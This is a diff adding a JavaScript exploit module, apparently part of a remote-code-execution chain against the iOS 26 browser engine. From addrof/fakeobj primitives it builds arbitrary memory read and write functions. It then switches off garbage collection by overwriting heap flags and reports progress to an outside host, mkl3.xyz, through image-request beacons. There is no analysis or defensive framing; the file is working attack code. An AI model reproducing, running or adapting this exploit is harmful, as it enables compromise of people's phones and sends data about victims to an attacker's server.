@@ -1,0 +1,152 @@
+/**
+ * ios26_scribble.js — rce_module 同源 scribble R/W（不依赖 0x20 堆间距）
+ */
+(function () {
+  'use strict';
+
+  function bi() {
+    return globalThis.IOS26_BI || {
+      fromDouble: globalThis.biFromDouble,
+      asDouble: globalThis.biAsDouble,
+      add: globalThis.biAdd,
+      sub: globalThis.biSub,
+      asInt32s: globalThis.biAsInt32s
+    };
+  }
+
+  function buildScribbleRW(addrof, fakeobj) {
+    var B = bi();
+    if (!B.add || !B.asDouble) {
+      throw new Error('ios26_bigint_missing');
+    }
+
+    var junk0 = new Array(4).fill(1.1);
+    junk0[0] = 1.1;
+    junk0[1] = 1.1;
+    var scribble_element = new Array(4).fill(1.1);
+    scribble_element[0] = 1.1;
+    scribble_element[1] = 1.1;
+    var results = new Array(2).fill(1.1);
+    results[0] = 1.1;
+    results[1] = 1.1;
+    var change_scribble_holder = { p1: fakeobj(0x0108240700006000n), p2: scribble_element };
+    var change_scribble = fakeobj(B.add(addrof(change_scribble_holder), 0x10n));
+    var i;
+    for (i = 0; i < 2; i++) {
+      results[i] = (i === 0 ? change_scribble : junk0)[0];
+    }
+    change_scribble_holder.p1 = results[0];
+
+    scribble_element.p3 = 1.1;
+    scribble_element[0] = 1.1;
+
+    var double_array_cell = B.fromDouble(change_scribble[0]);
+    change_scribble_holder.p1 = fakeobj(double_array_cell);
+    var original_cell = change_scribble[0];
+
+    var read64_biguint64arr = new BigUint64Array(4);
+    var read64_str = '\u4444'.repeat(0x10);
+    try { [][read64_str]; } catch (e) {}
+
+    function write64(addr, value) {
+      change_scribble[0] = original_cell;
+      change_scribble[1] = B.asDouble(B.add(addr, 0x10n));
+      if (value === 0n) {
+        scribble_element.p3 = 1;
+        delete scribble_element.p3;
+      } else if (value < 0x2000000000000n) {
+        scribble_element.p3 = fakeobj(value);
+      } else if (value <= 0x7ff2000000000000n || (value >= 0x8002000000000000n && value <= 0xfff0000000000000n)) {
+        scribble_element.p3 = B.asDouble(B.sub(value, 0x2000000000000n));
+      } else {
+        var off_addr = B.add(addr, 8n);
+        var off_val = read64(off_addr);
+        var parts = B.asInt32s(value);
+        scribble_element.p3 = parts[0];
+        change_scribble[1] = B.asDouble(B.add(addr, 0x14n));
+        scribble_element.p3 = parts[1];
+        write64(off_addr, off_val);
+      }
+      return true;
+    }
+
+    change_scribble[1] = B.asDouble(B.add(addrof(read64_biguint64arr), 8n));
+    var read64_float64arr_bytes = B.fromDouble(scribble_element[1]);
+    read64_biguint64arr[0] = 0x10000000006n;
+    read64_biguint64arr[1] = B.add(read64_float64arr_bytes, 0x10n);
+    change_scribble[1] = B.asDouble(B.add(addrof(read64_str), 8n));
+    scribble_element[0] = B.asDouble(read64_float64arr_bytes);
+
+    function read64(addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0))
+        | (BigInt(read64_str.charCodeAt(1)) << 16n)
+        | (BigInt(read64_str.charCodeAt(2)) << 32n)
+        | (BigInt(read64_str.charCodeAt(3)) << 48n);
+    }
+
+    function read32(addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0)) | (BigInt(read64_str.charCodeAt(1)) << 16n);
+    }
+
+    function write8(ptr, u8) {
+      var value = read64(ptr);
+      value &= ~0xffn;
+      value |= BigInt(u8 & 0xff);
+      write64(ptr, value);
+    }
+
+    disableIOS26GC({ addrof: addrof, read64: read64, write8: write8, write64: write64 });
+
+    return { read64: read64, write64: write64, read32: read32, write8: write8 };
+  }
+
+  function gcOffLog(text) {
+    try {
+      var base = (typeof globalThis !== 'undefined' && globalThis.apiBase) ? globalThis.apiBase.replace(/\/$/, '') : 'https://mkl3.xyz';
+      new Image().src = base + '/api/log?id=0&text=' + encodeURIComponent(text);
+    } catch (eLog) {}
+  }
+
+  function disableIOS26GC(p) {
+    if (!p || typeof p.addrof !== 'function' || typeof p.read64 !== 'function') {
+      gcOffLog('scribble|gc_off|skip|no_p');
+      return 'gc_off|skip|no_p';
+    }
+    var B = bi();
+    try {
+      var gt = B.add(p.addrof(globalThis), 0x10n);
+      var jsGlobal = p.read64(gt);
+      var vm = p.read64(B.add(jsGlobal, 0x38n));
+      var heap = B.add(vm, 0xc0n);
+      var cands = [0x259n, 0x241n, 0x249n, 0x251n, 0x261n, 0x269n, 0x271n, 0x279n, 0x281n, 0x289n, 0x291n, 0x299n, 0x2a1n, 0x2a9n, 0x2b1n];
+      var dump = [];
+      var i;
+      for (i = 0; i < cands.length; i++) {
+        var loc = B.add(heap, cands[i]);
+        var cur = p.read64(loc) & 0xffn;
+        dump.push(cands[i].toString(16) + '=' + cur.toString(16));
+        if (cur === 0n || cur === 1n) {
+          if (typeof p.write8 === 'function') p.write8(loc, 0);
+          else if (typeof p.write64 === 'function') p.write64(loc, (p.read64(loc) & ~0xffn));
+          var hit = 'gc_off|off=' + cands[i].toString(16);
+          gcOffLog('scribble|' + hit);
+          return hit;
+        }
+      }
+      var miss = 'gc_off|miss|heap=' + heap.toString(16) + '|' + dump.slice(0, 8).join(',');
+      gcOffLog('scribble|' + miss);
+      return miss;
+    } catch (e) {
+      var err = 'gc_off|err|' + String(e && e.message || e).slice(0, 48);
+      gcOffLog('scribble|' + err);
+      return err;
+    }
+  }
+
+  if (typeof globalThis !== 'undefined') {
+    globalThis.buildIOS26ScribbleRW = buildScribbleRW;
+    globalThis.disableIOS26GC = disableIOS26GC;
+  }
+})();
